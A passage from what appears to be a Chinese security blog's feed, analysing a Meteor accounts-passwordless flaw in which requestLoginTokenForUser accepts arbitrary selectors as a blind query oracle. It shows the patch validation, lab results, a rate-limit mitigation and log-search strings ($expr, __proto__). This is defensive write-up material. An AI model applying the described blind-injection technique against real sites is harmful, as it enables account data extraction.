+&lt;p&gt;命中那一次也不是只读：方法会  &lt;code&gt;Meteor.users.updateAsync&lt;/code&gt;  覆盖  &lt;code&gt;services.passwordless&lt;/code&gt; ，然后调  &lt;code&gt;Accounts.sendLoginTokenEmail&lt;/code&gt; ，默认配置下受害者会收到一封登录令牌邮件。上面靶场用  &lt;code&gt;_onCreateLoginTokenHook&lt;/code&gt;  把邮件关了，真实站点没有这个开关，所以每一次「是」都会留痕。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798675925716-2bnpr-meteor_oracle_cost.png?v=2&#34; alt=&#34;三种读法的成本&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;355-补的那段校验&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#355-补的那段校验&#34;&gt;#&lt;/a&gt; 3.5.5 补的那段校验&lt;/h2&gt;
+&lt;figure class=&#34;highlight js&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;check(payload, &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  selector: Accounts._userQueryValidator,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  userData: Match.Maybe(Match.ObjectIncluding(&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    username: Match.Optional(Match.OneOf(&lt;span class=&#34;built_in&#34;&gt;String&lt;/span&gt;, &lt;span class=&#34;literal&#34;&gt;null&lt;/span&gt;)),&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    email: Match.Optional(Match.OneOf(&lt;span class=&#34;built_in&#34;&gt;String&lt;/span&gt;, &lt;span class=&#34;literal&#34;&gt;null&lt;/span&gt;)),&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &amp;#125;)),&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  options: Match.Maybe(&lt;span class=&#34;built_in&#34;&gt;Object&lt;/span&gt;),&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;);&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;_userQueryValidator&lt;/code&gt;  用  &lt;code&gt;Match.Where&lt;/code&gt;  要求  &lt;code&gt;id&lt;/code&gt; 、 &lt;code&gt;username&lt;/code&gt; 、 &lt;code&gt;email&lt;/code&gt;  三个字段恰好有一个，且是  &lt;code&gt;Match.NonEmptyString&lt;/code&gt; 。补丁里还有一句注释，说这次  &lt;code&gt;check()&lt;/code&gt;  是为了让  &lt;code&gt;audit-argument-checks&lt;/code&gt;  能识别这个方法；也就是说在此之前，连那个专门查「方法参数有没有校验」的包都没把它算进来。版本线上 3.3.4 只修了 EJSON 那条原型污染（CVE-2026-162163），要同时修掉两个问题得跳到 3.4.4 或 3.5.5。&lt;/p&gt;
+&lt;p&gt;把这段原样搬到 3.5.3 的 app 里注册成  &lt;code&gt;lab.fixedCheck&lt;/code&gt; ，同一个 payload 对比：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;fixedCheck(expr selector) -&amp;gt; 400 Match failed&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;fixedCheck(email selector) -&amp;gt; ok passed&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;vulnerable method, same selector -&amp;gt; ok (matched)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;没升上去之前， &lt;code&gt;DDPRateLimiter.addRule(&amp;#123; name: &#39;requestLoginTokenForUser&#39;, type: &#39;method&#39;, userId: null &amp;#125;, 5, 10000)&lt;/code&gt;  只能把速度压到每秒半次，盲注还是能跑完，只是从 0.5 秒变成几分钟。&lt;/p&gt;
+&lt;figure class=&#34;highlight js&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;DDPRateLimiter.addRule(&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  name: &lt;span class=&#34;string&#34;&gt;&amp;#x27;requestLoginTokenForUser&amp;#x27;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  type: &lt;span class=&#34;string&#34;&gt;&amp;#x27;method&amp;#x27;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  userId: &lt;span class=&#34;literal&#34;&gt;null&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;, &lt;span class=&#34;number&#34;&gt;5&lt;/span&gt;, &lt;span class=&#34;number&#34;&gt;10000&lt;/span&gt;);&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;自查先看  &lt;code&gt;.meteor/release&lt;/code&gt;  和  &lt;code&gt;.meteor/versions&lt;/code&gt;  里  &lt;code&gt;accounts-passwordless&lt;/code&gt;  的版本：3.1.2 才带这段校验，3.1.1 及以前就是上面这份代码。没装这个包的应用不适用 CVE-2026-162164，但 EJSON 那条（CVE-2026-162163）照样要看 ejson 与 minimongo 的版本。DDP 帧默认不写日志，反代或 WAF 如果记录了 WebSocket 帧，搜  &lt;code&gt;requestLoginTokenForUser&lt;/code&gt; 、 &lt;code&gt;$expr&lt;/code&gt; 、 &lt;code&gt;__proto__&lt;/code&gt;  能找到尝试的痕迹，不过那只是线索，不是证据。&lt;/p&gt;
+&lt;p&gt;排查时最省事的判断法：同一个方法、同样的参数形状，只换一个谓词，看响应有没有差别。有差别，就说明对象型参数已经走到查询层了。&lt;/p&gt;
+ ]]></description>
+        </item>
         <item>
             <guid isPermalink="true">https://blog.wxl.pw/2026/12/30/kamal-proxy-path-prefix-unnormalized-cve-2026-162296/</guid>
             <title>kamal-proxy 0.10.0 用没清洗的路径选后端，//admin 和 %2f 都能回到主站</title>
